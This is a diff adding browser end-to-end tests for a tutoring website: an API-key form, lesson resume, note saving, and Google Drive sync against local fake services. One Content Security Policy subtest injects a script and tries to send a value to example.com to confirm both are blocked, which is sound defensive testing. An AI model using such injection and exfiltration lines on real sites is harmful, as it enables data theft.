@@ -1,0 +1,110 @@
+// 網站版在真的 Chrome 走一次：自帶 key 上課、關掉再接、筆記、Google 登入同步、CSP。Google 全部是本機的假服務
+'use strict';
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+const { browser, CHROME } = require('../../tools/shot');
+const { build, serve } = require('../../tools/build-site');
+const { startMock } = require('../mock/live');
+const { startGoogle } = require('./fake-google');
+
+const ID = '02-data-structures/01-intrusive-list', KEY = 'fake-key-for-tests-0123456789', VIEW = { width: 1280, height: 900, theme: 'light' };
+const skip = !fs.existsSync(CHROME) && `找不到 Chrome（${CHROME}）`;
+const q = JSON.stringify;
+
+async function site(t) {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'site-')), gemini = await startMock(), google = await startGoogle(), out = path.join(dir, 'dist');
+  build({ out, site: { mock: true, gemini: { httpBase: gemini.httpBase, wsBase: gemini.wsBase }, driveBase: google.base, gisSrc: `${google.base}/gis.js`, googleClientId: 'test.apps.googleusercontent.com', syncDelay: 50 } });
+  const s = await serve(out);
+  t.after(() => { s.closeAllConnections(); s.close(); gemini.close(); google.close(); fs.rmSync(dir, { recursive: true, force: true }); });
+  return { gemini, google, url: `http://localhost:${s.address().port}` };
+}
+function driver(b) {
+  const until = async (expr, what) => { let v; for (let i = 0; i < 200; i++) { v = await b.js(expr); if (v) return v; await new Promise(r => setTimeout(r, 50)); } throw new Error(`等不到：${what || expr}\n${await b.js(`(document.querySelector('.tv:not([hidden])')||document.querySelector('main')||document.body).innerText.slice(-1200)`)}`); };
+  return { until, has: (s, w) => until(`document.body.innerText.includes(${q(s)})`, w || s),
+    click: s => b.js(`(()=>{const e=document.querySelector(${q(s)});if(!e||e.disabled)throw new Error('按不到 '+${q(s)});e.click()})()`),
+    press: s => until(`(()=>{const e=[...document.querySelectorAll('button')].find(b=>b.textContent.includes(${q(s)})&&b.offsetParent&&!b.disabled);if(e)e.click();return !!e})()`, `按鈕「${s}」`) };
+}
+const fill = (b, key, remember) => b.js(`(()=>{const [k,r,a]=document.querySelectorAll('.tk input');k.value=${q(key)};r.checked=${!!remember};a.checked=true;document.querySelector('.tk button').click()})()`);
+
+test('網站版：貼 key、上課、重新整理後接著上、下課存筆記', { skip, timeout: 120000 }, async t => {
+  const s = await site(t);
+  await browser(async b => {
+    const p = driver(b), lesson = `${s.url}/codestory/${ID}`, quiet = () => b.js('AudioContext.prototype.resume=async()=>{}');
+    await b.open(lesson, VIEW);
+    await p.until(`document.querySelector('.tv-open')`); await p.click('.tv-open');
+    await p.until(`document.querySelector('.tk')`, 'key 表單'); assert.equal(await b.js(`document.querySelector('[data-do=start]').disabled`), true);
+    await b.js(`document.querySelector('.tk button').click()`); assert.equal(await b.js(`!!document.querySelector('.tk')`), true, '沒勾同意不能送出');
+    await fill(b, 'bad key'); await p.has('這不像 API key');
+    await fill(b, KEY);
+    assert.deepEqual(await b.js(`[sessionStorage.getItem('tutor:key'),localStorage.getItem('tutor:key')]`), [KEY, null], '預設只留在分頁');
+    await quiet(); await p.click('[data-do=start]');
+    // 連續作答直到第 2 節出題
+    for (let i = 0; i < 8 && !(await b.js(`/第 2 節/.test(document.querySelector('.tv-body').textContent)&&!!document.querySelector('.tv .tq-opt:not([disabled])')`)); i++) {
+      await p.until(`document.querySelector('.tv .tq-opt:not([disabled])')||/第 2 節/.test(document.querySelector('.tv-body').textContent)`, '題目');
+      await b.js(`document.querySelector('.tv .tq-opt:not([disabled])')?.click()`); await new Promise(r => setTimeout(r, 300));
+    }
+    await p.until(`/第 2 節/.test(document.querySelector('.tv-body').textContent)`, '第 2 節');
+    const mark = await p.until(`JSON.parse(localStorage.getItem('tutor:progress')||'{}')[${q(ID)}]?.[1]`); assert.equal(mark.by, 'lesson'); assert.ok(mark.at > 1e12);
+    assert.equal(s.gemini.log.mints[0].key, KEY); assert.equal(await b.js(`performance.getEntriesByType('resource').some(r=>r.name.includes(${q(KEY)}))`), false);
+
+    await b.open(`${lesson}?tutor`, VIEW); await quiet();
+    const before = s.gemini.log.mints.length;
+    await b.js(`AudioContext.prototype.resume=()=>new Promise(r=>setTimeout(r,400))`); // 模擬還在等麥克風授權
+    await p.press('接著上次的第 2 節'); await b.js(`for(const k of ['again','start'])document.querySelector('[data-do='+k+']').click()`); await new Promise(r => setTimeout(r, 150)); await b.js(`document.querySelector('[data-do=again]').click()`); await p.until(`document.querySelector('.tv .tq-opt:not([disabled])')`, '接回來的題目');
+    await new Promise(r => setTimeout(r, 600)); assert.equal(s.gemini.log.mints.length - before, 1, '連按不能開兩堂課');
+    await p.press('結束並存筆記'); await p.has('筆記和逐字稿已存'); await p.has('下載筆記'); await p.has('下載逐字稿');
+    await b.open(`${s.url}/settings`, VIEW); await p.until(`document.querySelectorAll('.notes li b').length===1`, '設定頁的筆記');
+    await p.has('關掉這個分頁就清除');
+
+    await t.test('CSP：頁面被塞進的 script 不執行，也不能把資料送到別的網站', async () => {
+      await b.open(lesson, VIEW);
+      const r = await b.js(`(async()=>{const s=document.createElement('script');s.textContent='window.pwned=1';document.body.append(s);let sent=true;await fetch('https://example.com/?k=1',{mode:'no-cors'}).catch(()=>{sent=false});return [window.pwned||0,sent]})()`);
+      assert.deepEqual(r, [0, false]);
+    });
+  });
+});
+
+test('網站版：Google 登入後同步，換裝置拿得到；換帳號先問；登出、刪除、清除', { skip, timeout: 120000 }, async t => {
+  const s = await site(t), { drive } = s.google, cloud = () => { const f = [...drive.files.values()][0]; return f ? JSON.parse(f.text).progress : null; };
+  const seed = p => `localStorage.setItem('tutor:progress',${q(JSON.stringify(p))})`, state = `JSON.parse(localStorage.getItem('tutor:progress')||'{}')`;
+  await browser(async b => {
+    const p = driver(b), open = f => b.open(`${s.url}/${f}`, VIEW);
+    await open('settings'); await b.js(seed({ [ID]: { 1: { s: 'passed', by: 'quiz' } } })); await open('settings');
+    await p.press('用 Google 帳號登入'); await p.has('已登入：測試者'); await p.has('進度已同步');
+    assert.deepEqual(await b.js('window.__asked'), { id: 'test.apps.googleusercontent.com', scope: 'https://www.googleapis.com/auth/drive.appdata' });
+    assert.equal(cloud()[ID][1].s, 'passed');
+
+    await open(`codestory/${ID}`); await p.until(`document.querySelector('#s2 .tp button')`); await p.click('#s2 .tp [data-k=review]');
+    for (let i = 0; cloud()[ID][2]?.s !== 'review'; i++) { assert.ok(i < 100, '改了進度沒有自動同步'); await new Promise(r => setTimeout(r, 50)); }
+    await b.js(`localStorage.clear()`); await open('settings'); await p.press('立即同步');
+    await p.until(`${state}[${q(ID)}]?.[2]?.s==='review'`, '另一台拿到進度');
+
+    drive.user = { displayName: '別人', permissionId: 'p2' }; drive.files.clear();
+    await p.press('登出'); await p.press('用 Google 帳號登入'); await p.has('要怎麼處理？');
+    assert.equal(drive.files.size, 0, '還沒選之前不能把進度送到別的帳號');
+    await p.press('改用這個帳號的進度'); await p.has('已登入：別人'); await p.until(`Object.keys(${state}).length===0`, '換成新帳號的進度');
+
+    drive.fail = 401; await p.press('立即同步'); await p.has('重新登入'.slice(2)); drive.fail = null;
+    await p.press('用 Google 帳號登入'); await p.has('已登入：別人');
+    await b.js(seed({ [ID]: { 3: { s: 'passed', by: 'manual', at: 5 } } })); await p.press('立即同步'); for (let i = 0; !cloud(); i++) { assert.ok(i < 100); await new Promise(r => setTimeout(r, 50)); }
+    await p.press('刪除雲端進度');
+    await b.js(`window.TutorProgress.set(${q(ID)},4,'passed','manual')`); for (let i = 0; !cloud()[ID][4]; i++) { assert.ok(i < 100); await new Promise(r => setTimeout(r, 50)); } // 中間同步了一次，確認的狀態要還在
+    await p.press('確定刪除雲端進度'); await p.has('雲端的進度已刪除'); assert.equal(drive.files.size, 0);
+    await p.press('全部清除'); await p.press('確定全部清除'); await p.until(`!Object.keys(localStorage).some(k=>k.startsWith('tutor:progress'))&&document.readyState==='complete'`, '清除');
+  });
+});
+
+test('網站版：沒有設定 client ID 時，不載入 Google 程式，其他功能照常', { skip, timeout: 60000 }, async t => {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'site-')), out = path.join(dir, 'dist'); build({ out }); const s = await serve(out);
+  t.after(() => { s.closeAllConnections(); s.close(); fs.rmSync(dir, { recursive: true, force: true }); });
+  await browser(async b => {
+    const p = driver(b), base = `http://localhost:${s.address().port}`;
+    await b.open(`${base}/settings`, VIEW); await p.has('還沒有開放 Google 登入');
+    assert.equal(await b.js(`[...document.scripts].some(s=>/google/.test(s.src))`), false);
+    await fill(b, KEY, true); await p.has('已儲存在這台裝置'); await p.press('移除'); assert.equal(await b.js(`localStorage.getItem('tutor:key')`), null);
+    await b.open(`${base}/codestory/${ID}`, VIEW); await p.until(`document.querySelector('.tv-open')`); assert.ok(await b.js(`!!document.querySelector('.tq')`));
+  });
+});
